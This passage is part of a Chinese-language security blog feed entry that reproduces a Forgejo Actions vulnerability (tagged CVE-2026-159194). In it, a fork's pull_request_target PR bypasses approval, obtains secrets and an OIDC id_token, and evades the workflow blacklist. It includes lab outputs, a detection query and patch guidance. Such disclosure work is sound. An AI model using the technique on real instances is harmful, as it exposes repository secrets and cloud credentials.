class=&#34;keyword&#34;&gt;WHERE&lt;/span&gt; r.trigger_event = &lt;span class=&#34;string&#34;&gt;&amp;#x27;pull_request_target&amp;#x27;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;keyword&#34;&gt;AND&lt;/span&gt; p.base_branch GLOB &lt;span class=&#34;string&#34;&gt;&amp;#x27;*-*-g*&amp;#x27;&lt;/span&gt;;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;命中的行再拿  &lt;code&gt;base_branch&lt;/code&gt;  跑一次  &lt;code&gt;git show-ref --verify refs/heads/&amp;lt;base_branch&amp;gt;&lt;/code&gt; ，返回非零就是「这个名字不是分支」的铁证。反过来，正常 PRT 的  &lt;code&gt;workflow_source_commit&lt;/code&gt;  等于 base 分支 tip、 &lt;code&gt;base_branch&lt;/code&gt;  能在 show-ref 里查到，一比对就能把误报分掉。 &lt;code&gt;need_approval=0&lt;/code&gt;  别当过滤器用 ——PRT 的正常 run 也是 0，它只能说明审批这道闸门压根没起作用。&lt;/p&gt;
+&lt;h2 id=&#34;补测oidc-与-workflow-黑名单&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#补测oidc-与-workflow-黑名单&#34;&gt;#&lt;/a&gt; 补测：OIDC 与 workflow 黑名单&lt;/h2&gt;
+&lt;h3 id=&#34;oidc开关不是-permissions&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#oidc开关不是-permissions&#34;&gt;#&lt;/a&gt; OIDC：开关不是  &lt;code&gt;permissions&lt;/code&gt;&lt;/h3&gt;
+&lt;p&gt;先在  &lt;code&gt;pwn.yml&lt;/code&gt;  同款 workflow 里只加 GitHub 风格的  &lt;code&gt;permissions: id-token: write&lt;/code&gt; ，job 里  &lt;code&gt;env | grep ID_TOKEN&lt;/code&gt;  看到的是：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;ACTIONS_ID_TOKEN_REQUEST_TOKEN=&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;ACTIONS_ID_TOKEN_REQUEST_URL=&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;URL 是空的。翻 runner v13.3.0 的  &lt;code&gt;act/jobparser&lt;/code&gt;  才看到  &lt;code&gt;EnableOpenIDConnect&lt;/code&gt;  读的是 workflow 顶层的  &lt;code&gt;enable-openid-connect: true&lt;/code&gt; （ &lt;code&gt;evaluateEnableOpenIDConnect&lt;/code&gt; ， &lt;code&gt;SingleWorkflow.EnableOpenIDConnect&lt;/code&gt; ）。把它加上再跑，同一个步骤变成：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;HAS_URL=yes&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;HAS_TOKEN=yes&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;URL_HEAD=http://127.0.0.1:3014/api/actions/_apis/pipelines/workflows/16/idtoken?placeholder=true&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;HTTP=200&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;1453 /home/fj/oidc_resp.json&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;workflow 写法&lt;/th&gt;
+&lt;th&gt;&lt;code&gt;ACTIONS_ID_TOKEN_REQUEST_URL&lt;/code&gt;&lt;/th&gt;
+&lt;th&gt;结果&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;permissions: id-token: write&lt;/code&gt; （GitHub 风格）&lt;/td&gt;
+&lt;td&gt;空&lt;/td&gt;
+&lt;td&gt;拿不到 id_token&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;enable-openid-connect: true&lt;/code&gt; （Forgejo）&lt;/td&gt;
+&lt;td&gt;有&lt;/td&gt;
+&lt;td&gt;HTTP 200，1440 字符 RS256 JWT&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;拿  &lt;code&gt;ACTIONS_ID_TOKEN_REQUEST_TOKEN&lt;/code&gt;  做 Bearer，往  &lt;code&gt;ACTIONS_ID_TOKEN_REQUEST_URL + &amp;quot;&amp;amp;audience=lab&amp;quot;&lt;/code&gt;  发 GET，返回  &lt;code&gt;&amp;#123;&amp;quot;value&amp;quot;:&amp;quot;&amp;lt;JWT&amp;gt;&amp;quot;&amp;#125;&lt;/code&gt; ，1440 字符的 RS256 令牌，解码 payload：&lt;/p&gt;
+&lt;figure class=&#34;highlight json&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&amp;#123;&lt;span class=&#34;attr&#34;&gt;&amp;quot;actor&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;attacker&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;aud&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;lab&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;base_ref&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;main-1-g43b65545fbc93b89f74e229ce3811af683e5b4a5&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; &lt;span class=&#34;attr&#34;&gt;&amp;quot;event_name&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;pull_request_target&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;iss&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;http://127.0.0.1:3014/api/actions&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; &lt;span class=&#34;attr&#34;&gt;&amp;quot;ref&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;refs/heads/main-1-g43b65545fbc93b89f74e229ce3811af683e5b4a5&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; &lt;span class=&#34;attr&#34;&gt;&amp;quot;repository&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;fjadmin/fjlab&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;run_id&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;16&amp;quot;&lt;/span&gt;,&lt;span class=&#34;attr&#34;&gt;&amp;quot;ref_type&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;branch&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; &lt;span class=&#34;attr&#34;&gt;&amp;quot;sha&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;43b65545fbc93b89f74e229ce3811af683e5b4a5&amp;quot;&lt;/span&gt;,&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; &lt;span class=&#34;attr&#34;&gt;&amp;quot;sub&amp;quot;&lt;/span&gt;:&lt;span class=&#34;string&#34;&gt;&amp;quot;repo:fjadmin/fjlab:ref:refs/heads/main-1-g43b6...&amp;quot;&lt;/span&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;sub&lt;/code&gt;  里的 ref 就是那串 describe 名。也就是说  &lt;code&gt;pull_request_target&lt;/code&gt;  下 fork 作者不只能拿 secret，还能拿到一枚被 OIDC 信任方认可的  &lt;code&gt;id_token&lt;/code&gt; ；如果仓库或组织在云上配了 OIDC 信任（按  &lt;code&gt;sub&lt;/code&gt;  匹配仓库 / 分支），这就是一条换云凭据的路。&lt;/p&gt;
+&lt;h3 id=&#34;workflow-黑名单头侧拦得住base-侧管不到&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#workflow-黑名单头侧拦得住base-侧管不到&#34;&gt;#&lt;/a&gt; workflow 黑名单：头侧拦得住，base 侧管不到&lt;/h3&gt;
+&lt;p&gt;&lt;code&gt;models/repo/repo_unit.go&lt;/code&gt;  的  &lt;code&gt;ActionsConfig.DisabledWorkflows&lt;/code&gt;  用来屏蔽指定 workflow， &lt;code&gt;notifier_helper.go:298-305&lt;/code&gt;  的循环是：&lt;/p&gt;
+&lt;figure class=&#34;highlight go&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;for&lt;/span&gt; _, wf := &lt;span class=&#34;keyword&#34;&gt;range&lt;/span&gt; workflows &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; actionsConfig.IsWorkflowDisabled(wf.EntryName) &amp;#123; &lt;span class=&#34;keyword&#34;&gt;continue&lt;/span&gt; &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; wf.TriggerEvent.Name != actions_module.GithubEventPullRequestTarget &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        detectedWorkflows = &lt;span class=&#34;built_in&#34;&gt;append&lt;/span&gt;(detectedWorkflows, wf)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &amp;#125;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;#125;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;workflows&lt;/code&gt;  是 head 侧检出来的那一份； &lt;code&gt;baseWorkflows&lt;/code&gt;  里的  &lt;code&gt;pull_request_target&lt;/code&gt;  在更上面（ &lt;code&gt;notifier_helper.go:278&lt;/code&gt; ）就已经  &lt;code&gt;append&lt;/code&gt;  进  &lt;code&gt;detectedWorkflows&lt;/code&gt;  了，这个循环根本看不到它们。&lt;/p&gt;
+&lt;p&gt;实测：把仓库的  &lt;code&gt;DisabledWorkflows&lt;/code&gt;  设成  &lt;code&gt;[&amp;quot;pwn.yml&amp;quot;,&amp;quot;oidc.yml&amp;quot;]&lt;/code&gt; ，再开一个 describe base 的 PR（#10）：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;id=18  workflow_id=oidc.yml  trigger_event=pull_request_target  status=1  pull_request_id=10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;id=19  workflow_id=pwn.yml   trigger_event=pull_request_target  status=1  pull_request_id=10&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;两个被拉黑的 workflow 照样跑成功。反向对照也做了：把  &lt;code&gt;pr.yml&lt;/code&gt; （ &lt;code&gt;on: pull_request&lt;/code&gt; ，在 head 侧）加进黑名单，给 PR #6 推一个 commit 触发 sync，结果只有 base 侧的  &lt;code&gt;main_prt.yml&lt;/code&gt;  出现新 run（id=20）， &lt;code&gt;pr.yml&lt;/code&gt;  一个新 run 都没有 —— 黑名单本身是生效的，漏的只是 base 侧那条路径。&lt;/p&gt;
+&lt;h2 id=&#34;收尾&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#收尾&#34;&gt;#&lt;/a&gt; 收尾&lt;/h2&gt;
+&lt;p&gt;这条漏洞的技术门槛不高：一个 fork、一个普通 PR、一个 describe 形态的 base 字符串。真正让人后怕的是它把「fork 首次贡献者必须审批」这道默认门禁整个跳过了，然后  &lt;code&gt;pull_request_target&lt;/code&gt;  的 secrets、只读 token、以及可选的 OIDC id_token 全部暴露给攻击者 commit 上的 workflow。15.0.15 / 17.0.5 之后， &lt;code&gt;IsBranchExist&lt;/code&gt;  回到  &lt;code&gt;show-ref --verify&lt;/code&gt; ，service 层和 notifier 层各加一道闸；仍跑旧版的实例，要么升级，要么先按官方公告把  &lt;code&gt;[actions] ENABLED = false&lt;/code&gt; 。已经开着 Actions 的实例，建议按上面第三条去核对一遍历史 run 里的  &lt;code&gt;workflow_source_commit&lt;/code&gt; 。&lt;/p&gt;
+</content>
+        <category term="CVE-2026-159194" />
+        <category term="Forgejo" />
+        <category term="Actions" />
+        <category term="pull_request_target" />
+        <category term="漏洞复现" />
+        <updated>2026-12-24T22:05:29.000Z</updated>
+    </entry>
+</feed>
